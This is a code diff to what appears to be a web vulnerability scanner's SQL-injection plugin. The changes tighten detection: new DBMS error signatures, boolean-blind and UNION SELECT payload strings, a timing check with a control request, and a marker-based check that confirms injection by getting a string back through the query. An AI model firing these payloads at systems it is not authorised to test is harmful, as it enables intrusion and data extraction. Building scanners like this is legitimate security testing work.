@@ -62,7 +62,8 @@ _SQL_ERROR_PATTERNS: Dict[str, List[str]] = {
         "pg_exec()",
         "pgerror",
         "pg_last_error",
-        "postgresql",
+        "psycopg2.errors",
+        "unterminated quoted string",
         "function pg_sleep",
         "unterminated quoted string at or near",
         "syntax error at end of input",
@@ -81,7 +82,9 @@ _SQL_ERROR_PATTERNS: Dict[str, List[str]] = {
         "incorrect syntax near",
     ],
     'Oracle': [
-        "ora-",
+        "ora-00933",
+        "ora-01756",
+        "ora-00936",
         "oracle error",
         "oracle driver",
         "oracle.jdbc",
@@ -89,20 +92,19 @@ _SQL_ERROR_PATTERNS: Dict[str, List[str]] = {
         "pl/sql:",
     ],
     'SQLite': [
-        "sqlite_",
-        "sqlite3.",
-        "sqlitedatabase",
-        "[sqlite]",
+        "sqlite_error",
+        "unrecognized token",
+        "no such column",
+        "no such table",
+        "selects to the left and right of union",
         "unable to open database file",
     ],
     'Generic': [
         "sql syntax",
         "sql error",
-        "database error",
         "query failed",
         "unexpected end of sql command",
         "sqlexception",
-        "jdbc",
     ],
 }
 
@@ -114,8 +116,10 @@ _ALL_ERROR_PATTERNS = [p for patterns in _SQL_ERROR_PATTERNS.values() for p in p
 
 _ERROR_PAYLOADS = ["'", '"', "';--", '";--', "' OR '1'='1", '" OR "1"="1']
 
-_BOOLEAN_TRUE_SUFFIXES = ["' AND '1'='1", "' AND 1=1--", '" AND "1"="1', '" AND 1=1--']
-_BOOLEAN_FALSE_SUFFIXES = ["' AND '1'='2", "' AND 1=2--", '" AND "1"="2', '" AND 1=2--']
+_BOOLEAN_TRUE_SUFFIXES = ["%')) AND 1=1--", "%' AND 1=1--", "')) AND 1=1--",
+    "' AND '1'='1", "' AND 1=1--", '" AND "1"="1', '" AND 1=1--']
+_BOOLEAN_FALSE_SUFFIXES = ["%')) AND 1=2--", "%' AND 1=2--", "')) AND 1=2--",
+    "' AND '1'='2", "' AND 1=2--", '" AND "1"="2', '" AND 1=2--']
 
 _TIME_PAYLOADS = [
     # MySQL
@@ -295,56 +299,36 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
     # ------------------------------------------------------------------
 
     def _test_parameter(
-        self,
-        url: str,
-        method: str,
-        param: str,
-        all_params: Dict[str, str],
-        config: Dict[str, Any],
+        self, url, method, param, all_params, config,
     ) -> List[VulnerabilityFinding]:
-        """Run all enabled SQLi techniques against a single parameter."""
-        findings: List[VulnerabilityFinding] = []
+        """Boolean and UNION prove; error-only is a candidate, not a verdict."""
         verify_ssl = config.get('verify_ssl', False)
         timeout = config.get('timeout', 10)
-
-        if config.get('test_error', True):
-            finding = self._test_error_based(url, method, param, all_params, verify_ssl, timeout)
-            if finding:
-                findings.append(finding)
-                return findings  # confirmed – no need to run more techniques
-
+        candidate = None
         if config.get('test_boolean', True):
-            finding = self._test_boolean_blind(url, method, param, all_params, verify_ssl, timeout)
-            if finding:
-                findings.append(finding)
-                return findings
-
-        if config.get('test_time', True):
-            finding = self._test_time_based(
-                url, method, param, all_params, verify_ssl, timeout,
-                time_delta=config.get('time_test_timeout_delta', 10),
-            )
-            if finding:
-                findings.append(finding)
-                return findings
-
-        if config.get('test_pd_payloads', True):
-            finding = self._test_pd_time_based(
-                url, method, param, all_params, verify_ssl, timeout,
-                limit=config.get('pd_payload_limit', 36))
-            if finding:
-                findings.append(finding)
-                return findings
-
+            f = self._test_boolean_blind(url, method, param, all_params, verify_ssl, timeout)
+            if f:
+                return [f]
         if config.get('test_union', True):
-            finding = self._test_union_based(
-                url, method, param, all_params, verify_ssl, timeout,
-                config.get('max_union_columns', 10)
-            )
-            if finding:
-                findings.append(finding)
-
-        return findings
+            f = self._test_union_based(url, method, param, all_params, verify_ssl,
+                                       timeout, config.get('max_union_columns', 12))
+            if f:
+                return [f]
+        if config.get('test_error', True):
+            candidate = self._test_error_based(url, method, param, all_params, verify_ssl, timeout)
+            if candidate and candidate.verified:
+                return [candidate]
+        if config.get('test_time', True):
+            f = self._test_time_based(url, method, param, all_params, verify_ssl, timeout,
+                                      time_delta=config.get('time_test_timeout_delta', 10))
+            if f:
+                return [f]
+        if config.get('test_pd_payloads', True):
+            f = self._test_pd_time_based(url, method, param, all_params, verify_ssl, timeout,
+                                         limit=config.get('pd_payload_limit', 36))
+            if f:
+                return [f]
+        return [candidate] if candidate else []
 
     # ------------------------------------------------------------------
     # Error-based detection
@@ -360,6 +344,14 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
         timeout: int,
     ) -> Optional[VulnerabilityFinding]:
         """Inject quote characters and detect DBMS error messages."""
+        baseline_bodies = []
+        for probe in (all_params.get(param, '1'), 'mgd7f3a9'):
+            bp = dict(all_params); bp[param] = probe
+            try:
+                baseline_bodies.append(
+                    self._send_request(url, method, bp, verify_ssl, timeout).text.lower())
+            except Exception:
+                pass
         for payload in _ERROR_PAYLOADS:
             test_params = dict(all_params)
             test_params[param] = payload
@@ -372,7 +364,7 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
             body_lower = response.text.lower()
             for dbms, patterns in _SQL_ERROR_PATTERNS.items():
                 for pattern in patterns:
-                    if pattern in body_lower:
+                    if pattern in body_lower and not any(pattern in b for b in baseline_bodies):
                         # Attempt data extraction to provide PoC evidence
                         extracted = self._attempt_data_extraction(
                             url, method, param, all_params, verify_ssl, timeout,
@@ -396,8 +388,8 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
                                 'user, schema names, and table data directly from error messages.'
                             )
                         else:
-                            confidence = 0.90
-                            verified = True
+                            confidence = 0.60
+                            verified = False
                             evidence = (
                                 f'Parameter: {param!r} | Method: {method} | '
                                 f'Payload: {payload!r} | '
@@ -470,6 +462,21 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
             false_differs = abs(false_len - true_len) > max(50, true_len * 0.05)
 
             if true_matches_baseline and false_differs:
+                # Confirm with mutated constants: 1=1 -> 7=7, 1=2 -> 7=8
+                def mutate(sfx, a, b):
+                    return (sfx.replace('1=1', f'{a}={a}').replace('1=2', f'{a}={b}')
+                               .replace("'1'='1'", f"'{a}'='{a}'").replace("'1'='2'", f"'{a}'='{b}'")
+                               .replace('"1"="1"', f'"{a}"="{a}"').replace('"1"="2"', f'"{a}"="{b}"'))
+                try:
+                    tp = dict(all_params); tp[param] = all_params.get(param, '1') + mutate(true_suffix, 7, 8)
+                    fp = dict(all_params); fp[param] = all_params.get(param, '1') + mutate(false_suffix, 7, 8)
+                    t2 = len(self._send_request(url, method, tp, verify_ssl, timeout).text)
+                    f2 = len(self._send_request(url, method, fp, verify_ssl, timeout).text)
+                except Exception:
+                    continue
+                if not (abs(t2 - baseline_len) < max(50, baseline_len * 0.05)
+                        and abs(f2 - t2) > max(50, t2 * 0.05)):
+                    continue
                 finding = VulnerabilityFinding(
                     vulnerability_type='sqli',
                     severity='high',
@@ -486,11 +493,12 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
                     ),
                     remediation=_REMEDIATION,
                     parameter=param,
-                    confidence=0.80,
+                    confidence=0.92,
+                    verified=True,
                     cwe_id='CWE-89',
                     successful_payloads=[true_suffix, false_suffix],
                 )
-                self._attach_vpoc(finding, true_response, true_suffix, 0.80, reproduction_steps="1. Send request with true SQL condition payload\n2. Send request with false SQL condition payload\n3. Compare response lengths to confirm boolean-based blind SQL injection")
+                self._attach_vpoc(finding, true_response, true_suffix, 0.92, reproduction_steps="1. Send request with true SQL condition payload\n2. Send request with false SQL condition payload\n3. Compare response lengths to confirm boolean-based blind SQL injection")
                 return finding
         return None
 
@@ -508,35 +516,52 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
         timeout: int,
         time_delta: int = 10,
     ) -> Optional[VulnerabilityFinding]:
-        """Inject sleep payloads and measure response time delta."""
+        """Sleep payload must beat baseline twice; control must stay fast."""
+        original = all_params.get(param, '1')
+
+        def timed(value):
+            tp = dict(all_params); tp[param] = value
+            start = time.monotonic()
+            self._send_request(url, method, tp, verify_ssl, timeout + time_delta)
+            return time.monotonic() - start
+
+        try:
+            baseline = timed(original)
+        except Exception:
+            return None
+        threshold = baseline + _TIME_THRESHOLD
         for payload in _TIME_PAYLOADS:
-            test_params = dict(all_params)
-            test_params[param] = all_params.get(param, '1') + payload
             try:
-                start = time.monotonic()
-                self._send_request(url, method, test_params, verify_ssl, timeout + time_delta)
-                elapsed = time.monotonic() - start
+                elapsed = timed(original + payload)
+                if elapsed < threshold:
+                    continue
+                control = timed(original)
+                if control > baseline + 2.0:
+                    logger.debug("SQLi timing control slow, discarding")
+                    return None
+                confirm = timed(original + payload)
             except Exception:
                 continue
-
-            if elapsed >= _TIME_THRESHOLD:
+            if confirm >= threshold:
                 return VulnerabilityFinding(
                     vulnerability_type='sqli',
                     severity='critical',
                     url=url,
                     description=(
-                        f'SQL injection (time-based blind) detected in parameter "{param}". '
-                        f'Response was delayed by {elapsed:.1f}s after injecting sleep payload.'
+                        f'SQL injection (time-based blind) confirmed in parameter "{param}". '
+                        'Sleep payload delayed response twice; benign control stayed fast.'
                     ),
                     evidence=(
                         f'Parameter: {param!r} | Method: {method} | '
-                        f'Payload: {payload!r} | '
-                        f'Response time: {elapsed:.2f}s (threshold: {_TIME_THRESHOLD}s)'
+                        f'Payload: {payload!r} | Baseline: {baseline:.2f}s | '
+                        f'Delayed: {elapsed:.2f}s, confirmed {confirm:.2f}s | '
+                        f'Control: {control:.2f}s'
                     ),
                     remediation=_REMEDIATION,
                     parameter=param,
-                    confidence=0.85,
+                    confidence=0.9,
                     cwe_id='CWE-89',
+                    verified=True,
                     successful_payloads=[payload],
                 )
         return None
@@ -612,97 +637,43 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
         return None
 
     def _test_union_based(
-        self,
-        url: str,
-        method: str,
-        param: str,
-        all_params: Dict[str, str],
-        verify_ssl: bool,
-        timeout: int,
-        max_columns: int,
+        self, url, method, param, all_params, verify_ssl, timeout, max_columns,
     ) -> Optional[VulnerabilityFinding]:
-        """Incrementally test UNION SELECT NULL payloads for column count alignment."""
-        for col_count in range(1, max_columns + 1):
-            nulls = ','.join(['NULL'] * col_count)
-            payload = f"' UNION SELECT {nulls}--"
-            test_params = dict(all_params)
-            test_params[param] = all_params.get(param, '1') + payload
-            try:
-                response = self._send_request(url, method, test_params, verify_ssl, timeout)
-            except Exception:
-                continue
-
-            body_lower = response.text.lower()
-            # Check if the response has fewer/no error signs and returns data
-            has_error = any(p in body_lower for p in _ALL_ERROR_PATTERNS)
-            if not has_error and response.status_code == 200 and len(response.text) > 100:
-                # Check previous column count to see if errors were present
-                if col_count > 1:
-                    prev_payload = f"' UNION SELECT {','.join(['NULL'] * (col_count - 1))}--"
-                    prev_params = dict(all_params)
-                    prev_params[param] = all_params.get(param, '1') + prev_payload
-                    try:
-                        prev_response = self._send_request(url, method, prev_params, verify_ssl, timeout)
-                        prev_has_error = any(p in prev_response.text.lower() for p in _ALL_ERROR_PATTERNS)
-                        if not prev_has_error:
-                            continue  # No column count transition detected
-                    except Exception:
-                        pass
-
-                # Attempt data extraction using the discovered column count
-                extracted = self._attempt_data_extraction(
-                    url, method, param, all_params, verify_ssl, timeout,
-                    technique='union', col_count=col_count
-                )
-                if extracted:
-                    confidence = 0.99
-                    verified = True
-                    evidence = (
-                        f'Parameter: {param!r} | Method: {method} | '
-                        f'Payload: {payload!r} | '
-                        f'Column count: {col_count} | '
-                        f'Response status: {response.status_code} | '
-                        f'Extracted data: {extracted}'
-                    )
-                    description = (
-                        f'SQL injection (UNION-based) detected in parameter "{param}". '
-                        f'UNION SELECT with {col_count} column(s) returned a valid response. '
-                        f'Data extraction confirmed: {extracted}. '
-                        'Attack scenario: An attacker can extract any data from the database '
-                        'including user credentials, sensitive records, and schema information.'
-                    )
-                else:
-                    confidence = 0.75
-                    verified = False
-                    evidence = (
-                        f'Parameter: {param!r} | Method: {method} | '
-                        f'Payload: {payload!r} | '
-                        f'Column count: {col_count} | '
-                        f'Response status: {response.status_code} | '
-                        f'Data extraction: not confirmed (manual PoC required)'
-                    )
-                    description = (
-                        f'SQL injection (UNION-based) detected in parameter "{param}". '
-                        f'UNION SELECT with {col_count} column(s) returned a valid response. '
-                        'Attack scenario: An attacker can potentially extract database contents '
-                        'using UNION SELECT. Provide a PoC extracting database name/version '
-                        'to confirm impact.'
-                    )
-                finding = VulnerabilityFinding(
-                    vulnerability_type='sqli',
-                    severity='critical',
-                    url=url,
-                    description=description,
-                    evidence=evidence,
-                    remediation=_REMEDIATION,
-                    parameter=param,
-                    confidence=confidence,
-                    cwe_id='CWE-89',
-                    verified=verified,
-                    successful_payloads=[payload],
-                )
-                self._attach_vpoc(finding, response, payload, confidence, reproduction_steps="1. Send request with SQL injection payload\n2. Observe SQL error in response")
-                return finding
+        """UNION with a unique marker; marker in response = extraction proof."""
+        marker = 'mgd7f3a9'
+        try:
+            base = self._send_request(url, method, dict(all_params), verify_ssl, timeout)
+            if marker in base.text:
+                return None
+        except Exception:
+            pass
+        prefixes = ["%')) UNION SELECT ", "')) UNION SELECT ",
+                    "%' UNION SELECT ", "' UNION SELECT ", '" UNION SELECT ']
+        original = all_params.get(param, '1')
+        for prefix in prefixes:
+            for col_count in range(1, max_columns + 1):
+                cols = [f"'{marker}'"] + [str(i) for i in range(2, col_count + 1)]
+                payload = f"{prefix}{','.join(cols)}--"
+                tp = dict(all_params); tp[param] = original + payload
+                try:
+                    response = self._send_request(url, method, tp, verify_ssl, timeout)
+                except Exception:
+                    continue
+                if marker in response.text:
+                    finding = VulnerabilityFinding(
+                        vulnerability_type='sqli', severity='critical', url=url,
+                        description=(f'SQL injection (UNION-based) in parameter "{param}". '
+                                     f'Marker extracted via {col_count}-column UNION SELECT.'),
+                        evidence=(f'Parameter: {param!r} | Method: {method} | '
+                                  f'Payload: {original + payload!r} | '
+                                  f'Column count: {col_count} | '
+                                  f'Marker {marker!r} returned in response'),
+                        remediation=_REMEDIATION, parameter=param, confidence=0.99,
+                        cwe_id='CWE-89', verified=True,
+                        successful_payloads=[original + payload])
+                    self._attach_vpoc(finding, response, payload, 0.99,
+                        reproduction_steps="1. Send UNION payload, 2. Observe marker in response")
+                    return finding
         return None
 
     # ------------------------------------------------------------------
@@ -821,6 +792,6 @@ class SQLiScannerPlugin(VPoCDetectorMixin, BaseScanPlugin):
             'test_boolean': True,
             'test_time': True,
             'test_union': True,
-            'max_union_columns': 10,
+            'max_union_columns': 12,
             'time_test_timeout_delta': 10,
         }
